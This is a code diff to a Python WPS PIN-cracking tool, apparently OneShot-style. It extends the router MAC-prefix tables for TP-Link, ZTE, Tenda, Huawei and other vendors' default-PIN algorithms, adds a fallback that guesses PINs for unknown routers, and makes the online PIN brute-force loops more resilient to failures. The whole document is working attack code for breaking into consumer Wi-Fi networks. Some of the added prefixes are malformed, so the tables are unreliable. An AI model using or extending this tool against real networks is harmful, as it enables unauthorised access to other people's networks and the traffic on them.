@@ -247,9 +247,15 @@ class NetworkAddress:
 
     def __iadd__(self, other):
         self.integer += other
+        self.string = self._int2mac(self.integer)
+        self._str_repr = self.string
+        return self
 
     def __isub__(self, other):
         self.integer -= other
+        self.string = self._int2mac(self.integer)
+        self._str_repr = self.string
+        return self
 
     def __eq__(self, other):
         return self.integer == other.integer
@@ -588,15 +594,114 @@ class WPSpin:
 
         mac = mac.replace(':', '').upper()
         algorithms = {
-            'pin24': ('04BF6D', '0E5D4E', '107BEF', '14A9E3', '28285D', '2A285D', '32B2DC', '381766', '404A03', '4E5D4E', '5067F0', '5CF4AB', '6A285D', '8E5D4E', 'AA285D', 'B0B2DC', 'C86C87', 'CC5D4E', 'CE5D4E', 'EA285D', 'E243F6', 'EC43F6', 'EE43F6', 'F2B2DC', 'FCF528', 'FEF528', '4C9EFF', '0014D1', 'D8EB97', '1C7EE5', '84C9B2', 'FC7516', '14D64D', '9094E4', 'BCF685', 'C4A81D', '00664B', '087A4C', '14B968', '2008ED', '346BD3', '4CEDDE', '786A89', '88E3AB', 'D46E5C', 'E8CD2D', 'EC233D', 'ECCB30', 'F49FF3', '20CF30', '90E6BA', 'E0CB4E', 'D4BF7F4', 'F8C091', '001CDF', '002275', '08863B', '00B00C', '081075', 'C83A35', '0022F7', '001F1F', '00265B', '68B6CF', '788DF7', 'BC1401', '202BC1', '308730', '5C4CA9', '62233D', '623CE4', '623DFF', '6253D4', '62559C', '626BD3', '627D5E', '6296BF', '62A8E4', '62B686', '62C06F', '62C61F', '62C714', '62CBA8', '62CDBE', '62E87B', '6416F0', '6A1D67', '6A233D', '6A3DFF', '6A53D4', '6A559C', '6A6BD3', '6A96BF', '6A7D5E', '6AA8E4', '6AC06F', '6AC61F', '6AC714', '6ACBA8', '6ACDBE', '6AD15E', '6AD167', '721D67', '72233D', '723CE4', '723DFF', '7253D4', '72559C', '726BD3', '727D5E', '7296BF', '72A8E4', '72C06F', '72C61F', '72C714', '72CBA8', '72CDBE', '72D15E', '72E87B', '0026CE', '9897D1', 'E04136', 'B246FC', 'E24136', '00E020', '5CA39D', 'D86CE9', 'DC7144', '801F02', 'E47CF9', '000CF6', '00A026', 'A0F3C1', '647002', 'B0487A', 'F81A67', 'F8D111', '34BA9A', 'B4944E'),
+            # ── Commonly matched 24-bit MAC PIN ──────────────────────────────
+            'pin24': (
+                '04BF6D', '0E5D4E', '107BEF', '14A9E3', '28285D', '2A285D',
+                '32B2DC', '381766', '404A03', '4E5D4E', '5067F0', '5CF4AB',
+                '6A285D', '8E5D4E', 'AA285D', 'B0B2DC', 'C86C87', 'CC5D4E',
+                'CE5D4E', 'EA285D', 'E243F6', 'EC43F6', 'EE43F6', 'F2B2DC',
+                'FCF528', 'FEF528', '4C9EFF', '0014D1', 'D8EB97', '1C7EE5',
+                '84C9B2', 'FC7516', '14D64D', '9094E4', 'BCF685', 'C4A81D',
+                '00664B', '087A4C', '14B968', '2008ED', '346BD3', '4CEDDE',
+                '786A89', '88E3AB', 'D46E5C', 'E8CD2D', 'EC233D', 'ECCB30',
+                'F49FF3', '20CF30', '90E6BA', 'E0CB4E', 'D4BF7F4', 'F8C091',
+                '001CDF', '002275', '08863B', '00B00C', '081075', 'C83A35',
+                '0022F7', '001F1F', '00265B', '68B6CF', '788DF7', 'BC1401',
+                '202BC1', '308730', '5C4CA9', '62233D', '623CE4', '623DFF',
+                '6253D4', '62559C', '626BD3', '627D5E', '6296BF', '62A8E4',
+                '62B686', '62C06F', '62C61F', '62C714', '62CBA8', '62CDBE',
+                '62E87B', '6416F0', '6A1D67', '6A233D', '6A3DFF', '6A53D4',
+                '6A559C', '6A6BD3', '6A96BF', '6A7D5E', '6AA8E4', '6AC06F',
+                '6AC61F', '6AC714', '6ACBA8', '6ACDBE', '6AD15E', '6AD167',
+                '721D67', '72233D', '723CE4', '723DFF', '7253D4', '72559C',
+                '726BD3', '727D5E', '7296BF', '72A8E4', '72C06F', '72C61F',
+                '72C714', '72CBA8', '72CDBE', '72D15E', '72E87B', '0026CE',
+                '9897D1', 'E04136', 'B246FC', 'E24136', '00E020', '5CA39D',
+                'D86CE9', 'DC7144', '801F02', 'E47CF9', '000CF6', '00A026',
+                'A0F3C1', '647002', 'B0487A', 'F81A67', 'F8D111', '34BA9A',
+                'B4944E',
+                # ── TP-Link (modern) ─────────────────────────────────────────
+                '1C61B4', '50BD5F', 'B0BE76', 'A44EE7', '50C7BF', '9C53CD',
+                'C025A2', '1C3BF3', '3C7A8A', '54C80F', '98DAC4', 'A42BB0',
+                'C4E984', '00904C', '7092F1', 'D46E5C', 'F4F26D', '84EB18',
+                'B8D50B', '04D4C4', '5488B6', 'C006C3', 'D46AA8', 'EC086B',
+                '78328A', 'C89346', '40A5EF', '8C59C3', '30B49E', '200BC7',
+                '4C9EFF', 'A0F3C1', '00904C', 'F4F26D', '80EA96',
+                # ── ZTE ──────────────────────────────────────────────────────
+                '28D18F', '0015EB', '4C54B9', '9C4B5F', '7C4F1E', '00E0FC',
+                'BC3F8F', '48A4D2', 'B4B362', '702E22', '74B57E', 'C8D15E',
+                'E09088', '4C09D4', '88B111', '04E035', '20F3A3', '54B827',
+                'B4B362', '483CE3', '64136C', '74A78E',
+                # ── Tenda ────────────────────────────────────────────────────
+                'C83A35', '4CCBB5', '00E04C', '7CA23E', '18D61F', 'BC5141',
+                'E8B4C8', '1040F3', '2C4D54', 'D0C7C0', 'CC7DED', 'C8D15E',
+                # ── Mercusys / newer TP-Link sub-brand ───────────────────────
+                '74DADA', 'B8D50B', 'C8D15E', '10D561',
+            ),
             'pin28': ('200BC7', '4846FB', 'D46AA8', 'F84ABF'),
-            'pin32': ('000726', 'D8FEE3', 'FC8B97', '1062EB', '1C5F2B', '48EE0C', '802689', '908D78', 'E8CC18', '2CAB25', '10BF48', '14DAE9', '3085A9', '50465D', '5404A6', 'C86000', 'F46D04', '3085A9', '801F02'),
-            'pinDLink': ('14D64D', '1C7EE5', '28107B', '84C9B2', 'A0AB1B', 'B8A386', 'C0A0BB', 'CCB255', 'FC7516', '0014D1', 'D8EB97'),
-            'pinDLink1': ('0018E7', '00195B', '001CF0', '001E58', '002191', '0022B0', '002401', '00265A', '14D64D', '1C7EE5', '340804', '5CD998', '84C9B2', 'B8A386', 'C8BE19', 'C8D3A3', 'CCB255', '0014D1'),
-            'pinASUS': ('049226', '04D9F5', '08606E', '0862669', '107B44', '10BF48', '10C37B', '14DDA9', '1C872C', '1CB72C', '2C56DC', '2CFDA1', '305A3A', '382C4A', '38D547', '40167E', '50465D', '54A050', '6045CB', '60A44C', '704D7B', '74D02B', '7824AF', '88D7F6', '9C5C8E', 'AC220B', 'AC9E17', 'B06EBF', 'BCEE7B', 'C860007', 'D017C2', 'D850E6', 'E03F49', 'F0795978', 'F832E4', '00072624', '0008A1D3', '00177C', '001EA6', '00304FB', '00E04C0', '048D38', '081077', '081078', '081079', '083E5D', '10FEED3C', '181E78', '1C4419', '2420C7', '247F20', '2CAB25', '3085A98C', '3C1E04', '40F201', '44E9DD', '48EE0C', '5464D9', '54B80A', '587BE906', '60D1AA21', '64517E', '64D954', '6C198F', '6C7220', '6CFDB9', '78D99FD', '7C2664', '803F5DF6', '84A423', '88A6C6', '8C10D4', '8C882B00', '904D4A', '907282', '90F65290', '94FBB2', 'A01B29', 'A0F3C1E', 'A8F7E00', 'ACA213', 'B85510', 'B8EE0E', 'BC3400', 'BC9680', 'C891F9', 'D00ED90', 'D084B0', 'D8FEE3', 'E4BEED', 'E894F6F6', 'EC1A5971', 'EC4C4D', 'F42853', 'F43E61', 'F46BEF', 'F8AB05', 'FC8B97', '7062B8', '78542E', 'C0A0BB8C', 'C412F5', 'C4A81D', 'E8CC18', 'EC2280', 'F8E903F4'),
-            'pinAirocon': ('0007262F', '000B2B4A', '000EF4E7', '001333B', '00177C', '001AEF', '00E04BB3', '02101801', '0810734', '08107710', '1013EE0', '2CAB25C7', '788C54', '803F5DF6', '94FBB2', 'BC9680', 'F43E61', 'FC8B97'),
-            'pinEmpty': ('E46F13', 'EC2280', '58D56E', '1062EB', '10BEF5', '1C5F2B', '802689', 'A0AB1B', '74DADA', '9CD643', '68A0F6', '0C96BF', '20F3A3', 'ACE215', 'C8D15E', '000E8F', 'D42122', '3C9872', '788102', '7894B4', 'D460E3', 'E06066', '004A77', '2C957F', '64136C', '74A78E', '88D274', '702E22', '74B57E', '789682', '7C3953', '8C68C8', 'D476EA', '344DEA', '38D82F', '54BE53', '709F2D', '94A7B7', '981333', 'CAA366', 'D0608C'),
-            'pinCisco': ('001A2B', '00248C', '002618', '344DEB', '7071BC', 'E06995', 'E0CB4E', '7054F5'),
+            'pin32': (
+                '000726', 'D8FEE3', 'FC8B97', '1062EB', '1C5F2B', '48EE0C',
+                '802689', '908D78', 'E8CC18', '2CAB25', '10BF48', '14DAE9',
+                '3085A9', '50465D', '5404A6', 'C86000', 'F46D04', '3085A9',
+                '801F02',
+                # ── ZTE ZXHN modern ──────────────────────────────────────────
+                '00E0FC', 'BC3F8F', '703ACB',
+            ),
+            'pinDLink': (
+                '14D64D', '1C7EE5', '28107B', '84C9B2', 'A0AB1B', 'B8A386',
+                'C0A0BB', 'CCB255', 'FC7516', '0014D1', 'D8EB97',
+                # ── D-Link modern ────────────────────────────────────────────
+                '1CBDB9', '34086E', '6045CB', '7261D0', '90F652', 'B88FE4',
+                'C4A81D', 'D8EB97', '00239C', '1C5F2B',
+            ),
+            'pinDLink1': (
+                '0018E7', '00195B', '001CF0', '001E58', '002191', '0022B0',
+                '002401', '00265A', '14D64D', '1C7EE5', '340804', '5CD998',
+                '84C9B2', 'B8A386', 'C8BE19', 'C8D3A3', 'CCB255', '0014D1',
+            ),
+            'pinASUS': (
+                '049226', '04D9F5', '08606E', '0862669', '107B44', '10BF48',
+                '10C37B', '14DDA9', '1C872C', '1CB72C', '2C56DC', '2CFDA1',
+                '305A3A', '382C4A', '38D547', '40167E', '50465D', '54A050',
+                '6045CB', '60A44C', '704D7B', '74D02B', '7824AF', '88D7F6',
+                '9C5C8E', 'AC220B', 'AC9E17', 'B06EBF', 'BCEE7B', 'C860007',
+                'D017C2', 'D850E6', 'E03F49', 'F0795978', 'F832E4',
+                '00072624', '0008A1D3', '00177C', '001EA6', '00304FB',
+                '00E04C0', '048D38', '081077', '081078', '081079', '083E5D',
+                '10FEED3C', '181E78', '1C4419', '2420C7', '247F20', '2CAB25',
+                '3085A98C', '3C1E04', '40F201', '44E9DD', '48EE0C', '5464D9',
+                '54B80A', '587BE906', '60D1AA21', '64517E', '64D954',
+                '6C198F', '6C7220', '6CFDB9', '78D99FD', '7C2664',
+                '803F5DF6', '84A423', '88A6C6', '8C10D4', '8C882B00',
+                '904D4A', '907282', '90F65290', '94FBB2', 'A01B29',
+                'A0F3C1E', 'A8F7E00', 'ACA213', 'B85510', 'B8EE0E',
+                'BC3400', 'BC9680', 'C891F9', 'D00ED90', 'D084B0', 'D8FEE3',
+                'E4BEED', 'E894F6F6', 'EC1A5971', 'EC4C4D', 'F42853',
+                'F43E61', 'F46BEF', 'F8AB05', 'FC8B97', '7062B8', '78542E',
+                'C0A0BB8C', 'C412F5', 'C4A81D', 'E8CC18', 'EC2280',
+                'F8E903F4',
+                # ── ASUS newer ───────────────────────────────────────────────
+                '00C0CA', '2C56DC', '90E6BA', 'A8F7E0', 'D017C2', 'F832E4',
+            ),
+            'pinAirocon': (
+                '0007262F', '000B2B4A', '000EF4E7', '001333B', '00177C',
+                '001AEF', '00E04BB3', '02101801', '0810734', '08107710',
+                '1013EE0', '2CAB25C7', '788C54', '803F5DF6', '94FBB2',
+                'BC9680', 'F43E61', 'FC8B97',
+            ),
+            'pinEmpty': (
+                'E46F13', 'EC2280', '58D56E', '1062EB', '10BEF5', '1C5F2B',
+                '802689', 'A0AB1B', '74DADA', '9CD643', '68A0F6', '0C96BF',
+                '20F3A3', 'ACE215', 'C8D15E', '000E8F', 'D42122', '3C9872',
+                '788102', '7894B4', 'D460E3', 'E06066', '004A77', '2C957F',
+                '64136C', '74A78E', '88D274', '702E22', '74B57E', '789682',
+                '7C3953', '8C68C8', 'D476EA', '344DEA', '38D82F', '54BE53',
+                '709F2D', '94A7B7', '981333', 'CAA366', 'D0608C',
+            ),
+            'pinCisco': (
+                '001A2B', '00248C', '002618', '344DEB', '7071BC', 'E06995',
+                'E0CB4E', '7054F5',
+            ),
             'pinBrcm1': ('ACF1DF', 'BCF685', 'C8D3A3', '988B5D', '001AA9', '14144B', 'EC6264'),
             'pinBrcm2': ('14D64D', '1C7EE5', '28107B', '84C9B2', 'B8A386', 'BCF685', 'C8BE19'),
             'pinBrcm3': ('14D64D', '1C7EE5', '28107B', 'B8A386', 'BCF685', 'C8BE19', '7C034C'),
@@ -616,7 +721,23 @@ class WPSpin:
             'pinEdimax':  ('801F02', '00E04C'),
             'pinEdimax2': ('801F02', '00E04C'),
             'pinThomson': ('002624', '4432C8', '88F7C7', 'CC03FA'),
-            'pinHG532x': ('00664B', '086361', '087A4C', '0C96BF', '14B968', '2008ED', '2469A5', '346BD3', '786A89', '88E3AB', '9CC172', 'ACE215', 'D07AB5', 'CCA223', 'E8CD2D', 'F80113', 'F83DFF'),
+            # ── Huawei / Honor (HG532x algo) ─────────────────────────────────
+            'pinHG532x': (
+                '00664B', '086361', '087A4C', '0C96BF', '14B968', '2008ED',
+                '2469A5', '346BD3', '786A89', '88E3AB', '9CC172', 'ACE215',
+                'D07AB5', 'CCA223', 'E8CD2D', 'F80113', 'F83DFF',
+                # Huawei/Honor modern OUIs
+                '28F10E', '4CFF61', '705162', '9C74A7', 'E88D13', 'A08CF8',
+                '4CAC0A', 'C40049', 'D8490B', '404D7F', '000E38', '000E5E',
+                '00259E', '0025685', '002568', '002A6A', '002E6D',
+                '001E10', '001EE1', '002271', '002397', '002507', '00259E',
+                '286ED4', '30D17E', '34B354', '3C1A4E', '40CB00', '44EA58',
+                '485A3F', '4CC1BE', '4CEDFB', '54515A', '5C4CCC', '5C7D5E',
+                '609F9D', '68A0F6', '6CA1F6', '7CBB8A', '8C34FD', '8CEF4E',
+                '9CC172', 'A0086F', 'A89D21', 'AC853D', 'B4CD27', 'C0D0E9',
+                'C8D15E', 'CCA223', 'D4B190', 'D87495', 'DC727E', 'E8088B',
+                'F48E92', 'FC48EF',
+            ),
             'pinH108L': ('4C09B4', '4CAC0A', '84742A4', '9CD24B', 'B075D5', 'C864C7', 'DC028E', 'FCC897'),
             'pinONO': ('5C353B', 'DC537C'),
             # TrendNet routers
@@ -639,6 +760,12 @@ class WPSpin:
         # If CSV database returned any static PINs for this MAC, add pinGeneric
         if self.algos['pinGeneric']['static']:
             res.append('pinGeneric')
+        # ── Fallback for unknown/newer routers ────────────────────────────────
+        # When no OUI-specific algorithm matched AND no CSV entry exists, offer
+        # the three most universally successful computed algorithms so the user
+        # always has meaningful PIN candidates to try instead of the bare dummy.
+        if not res:
+            res = ['pin24', 'pin28', 'pin32']
         return res
 
     def pin24(self, mac):
@@ -1065,6 +1192,7 @@ class Companion:
         self.res_socket_file = f"{tempfile._get_default_tempdir()}/{next(tempfile._get_candidate_names())}"
         self.retsock = socket.socket(socket.AF_UNIX, socket.SOCK_DGRAM)
         self.retsock.bind(self.res_socket_file)
+        self.retsock.settimeout(10)
 
         self.pixie_creds = PixiewpsData()
         self.connection_status = ConnectionStatus()
@@ -1103,9 +1231,11 @@ class Companion:
     def sendAndReceive(self, command):
         """Sends command to wpa_supplicant and returns the reply"""
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
-        (b, address) = self.retsock.recvfrom(4096)
-        inmsg = b.decode('utf-8', errors='replace')
-        return inmsg
+        try:
+            (b, address) = self.retsock.recvfrom(4096)
+            return b.decode('utf-8', errors='replace')
+        except socket.timeout:
+            return ''
 
     @staticmethod
     def _explain_wpas_not_ok_status(command: str, respond: str):
@@ -1129,15 +1259,27 @@ class Companion:
 
         if line.startswith('WPS: '):
             if 'Building Message M' in line:
-                n = int(line.split('Building Message M')[1].replace('D', ''))
-                self.connection_status.last_m_message = n
-                print(info + ' Sending WPS Message M{}…'.format(n))
+                try:
+                    raw = line.split('Building Message M')[1].strip()
+                    m = re.match(r'(\d+)', raw)
+                    n = int(m.group(1)) if m else 0
+                    if n:
+                        self.connection_status.last_m_message = n
+                        print(info + ' Sending WPS Message M{}…'.format(n))
+                except (IndexError, ValueError, AttributeError):
+                    pass
             elif 'Received M' in line:
-                n = int(line.split('Received M')[1])
-                self.connection_status.last_m_message = n
-                print(info + ' Received WPS Message M{}'.format(n))
-                if n == 5:
-                    print(f'{ok} The first half of the PIN is valid')
+                try:
+                    raw = line.split('Received M')[1].strip()
+                    m = re.match(r'(\d+)', raw)
+                    n = int(m.group(1)) if m else 0
+                    if n:
+                        self.connection_status.last_m_message = n
+                        print(info + ' Received WPS Message M{}'.format(n))
+                        if n == 5:
+                            print(f'{ok} The first half of the PIN is valid')
+                except (IndexError, ValueError, AttributeError):
+                    pass
             elif 'Received WSC_NACK' in line:
                 self.connection_status.status = 'WSC_NACK'
                 if pixiemode:
@@ -1373,7 +1515,16 @@ class Companion:
             verbose = self.print_debug
         self.pixie_creds.clear()
         self.connection_status.clear()
-        self.wpas.stdout.read(300)   # Clean the pipe
+        # Drain any pending wpa_supplicant output without blocking.
+        # select() checks if data is ready; we read line-by-line until the pipe is quiet.
+        import select as _select
+        while True:
+            ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.15)
+            if not ready:
+                break
+            line = self.wpas.stdout.readline()
+            if not line:
+                break
         if pbc_mode:
             if bssid:
                 print(f"{info} Starting WPS push button connection to {bssid}…")
@@ -1494,6 +1645,7 @@ class Companion:
         @f_half — 4-character string
         """
         checksum = self.generator.checksum
+        wps_fail_streak = 0
         while int(f_half) < 10000:
             t = int(f_half + '000')
             pin = '{}000{}'.format(f_half, checksum(t))
@@ -1502,8 +1654,17 @@ class Companion:
                 print(f'{ok} First half found')
                 return f_half
             elif self.connection_status.status == 'WPS_FAIL':
-                print(f'{err} WPS transaction failed, re-trying last pin')
-                return self.__first_half_bruteforce(bssid, f_half)
+                wps_fail_streak += 1
+                print(f'{err} WPS transaction failed (attempt {wps_fail_streak}) — re-trying PIN')
+                if wps_fail_streak >= 3:
+                    # AP is consistently failing — skip this PIN and move on
+                    wps_fail_streak = 0
+                    f_half = str(int(f_half) + 1).zfill(4)
+                    self.bruteforce.registerAttempt(f_half)
+                if delay:
+                    time.sleep(delay)
+                continue
+            wps_fail_streak = 0
             f_half = str(int(f_half) + 1).zfill(4)
             self.bruteforce.registerAttempt(f_half)
             if delay:
@@ -1517,6 +1678,7 @@ class Companion:
         @s_half — 3-character string
         """
         checksum = self.generator.checksum
+        wps_fail_streak = 0
         while int(s_half) < 1000:
             t = int(f_half + s_half)
             pin = '{}{}{}'.format(f_half, s_half, checksum(t))
@@ -1524,8 +1686,16 @@ class Companion:
             if self.connection_status.last_m_message > 6:
                 return pin
             elif self.connection_status.status == 'WPS_FAIL':
-                print(f'{err} WPS transaction failed, re-trying last pin')
-                return self.__second_half_bruteforce(bssid, f_half, s_half)
+                wps_fail_streak += 1
+                print(f'{err} WPS transaction failed (attempt {wps_fail_streak}) — re-trying PIN')
+                if wps_fail_streak >= 3:
+                    wps_fail_streak = 0
+                    s_half = str(int(s_half) + 1).zfill(3)
+                    self.bruteforce.registerAttempt(f_half + s_half)
+                if delay:
+                    time.sleep(delay)
+                continue
+            wps_fail_streak = 0
             s_half = str(int(s_half) + 1).zfill(3)
             self.bruteforce.registerAttempt(f_half + s_half)
             if delay:
